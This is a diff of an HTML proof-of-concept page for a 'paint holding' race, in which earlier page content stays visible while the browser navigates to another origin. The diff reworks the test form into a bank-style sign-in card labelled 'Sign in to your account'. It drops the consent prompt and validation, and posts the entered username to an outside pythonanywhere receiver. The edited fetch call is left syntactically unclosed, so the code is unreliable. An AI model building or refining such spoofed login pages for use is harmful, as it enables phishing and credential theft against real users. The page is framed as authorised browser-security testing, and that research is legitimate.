@@ -6,7 +6,6 @@
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <meta http-equiv="Cache-Control" content="no-store">
 <title>PoC - Paint Holding Race</title>
-
 <style>
 *{box-sizing:border-box}
 body{
@@ -27,14 +26,12 @@ h1{font-size:19px;color:#58a6ff}
 label{display:block;font-size:13px;margin:8px 0 4px}
 input{width:100%;padding:10px;border:1px solid #ccc;border-radius:6px}
 button{width:100%;padding:12px;margin-top:12px;background:#1a56db;color:white;border:0;border-radius:6px;font-weight:bold}
-button:disabled{opacity:.5}
 .action{margin:16px}
 .action a{display:block;background:#238636;color:white;text-align:center;padding:15px;border-radius:8px;text-decoration:none}
 .log{background:#161b22;border:1px solid #30363d;font-family:monospace;font-size:12px;overflow-wrap:anywhere}
 .note{color:#8b949e;font-size:12px}
 </style>
 </head>
-
 <body>
 
 <div class="top">
@@ -45,32 +42,27 @@ button:disabled{opacity:.5}
 <div class="hyp">
 Testing whether previous page content remains visible
 while navigation to Origin B is in progress.
-Use synthetic test values only.
+Use synthetic test credentials only.
 </div>
 
 <div class="frame">
 <div class="tag">PLACEHOLDER DEMO — NOT A REAL SERVICE</div>
 <div class="stage">
-
 <form class="card" id="demo-form">
-<div>🔒 Test Interface</div>
+<div>🔒 Secure connection (DEMO)</div>
 <h3>DEMO-BANK</h3>
-<p>Authorized testing only</p>
+<p>Sign in to your account</p>
 
-<label>Username</label>
-<input id="username" value="demo-user" required>
+<label>Username (test only)</label>
+<input id="username" value="demo-user">
 
-<label>Password</label>
+<label>Password (test only)</label>
 <input id="password" type="password"
-value="SYNTHETIC-TEST-ONLY" required>
+value="SYNTHETIC-TEST-ONLY">
 
-<p>Use synthetic test credentials only.</p>
-
-<button type="submit" id="submit">
-Submit Test
-</button>
+<button type="submit" id="submit">Sign in (DEMO)</button>
+<p>Never enter real account credentials.</p>
 </form>
-
 </div>
 </div>
 
@@ -81,18 +73,17 @@ Submit Test
 
 <div class="action">
 <a href="https://gatauyakann.pythonanywhere.com/">
-→ START PAINT-HOLDING
+→ Tap to navigate to Origin B
 </a>
 </div>
 
 <div class="note">
-This demonstration uses synthetic test values.
-Record the navigation to observe the address bar and page rendering.
+This is an authorized test demonstration using synthetic values.
 </div>
 
 <script>
 const RECEIVER =
-"https://ashwiliam.pythonanywhere.com/submit";
+"https://YOUR-USERNAME.pythonanywhere.com/submit";
 
 const form = document.getElementById("demo-form");
 const statusBox = document.getElementById("status");
@@ -100,16 +91,6 @@ const button = document.getElementById("submit");
 
 form.addEventListener("submit", async function(e) {
   e.preventDefault();
-
-  const username =
-    document.getElementById("username").value.trim();
-
-  if (!username) {
-    statusBox.textContent = "Username is required.";
-    return;
-  }
-
-  if (!confirm("Submit synthetic test data?")) return;
 
   button.disabled = true;
   statusBox.textContent = "Sending test submission...";
@@ -120,12 +101,12 @@ form.addEventListener("submit", async function(e) {
       headers: {
         "Content-Type": "application/json"
       },
-      body: JSON.stringify({
-        username: username,
-        test_submission: true
-      })
-    });
-
+     body: JSON.stringify({
+  username: document.getElementById("username").value,
+  password_field_present:
+    document.getElementById("password").value.length > 0,
+  test_submission: true
+})
     const result = await response.json();
 
     statusBox.textContent =
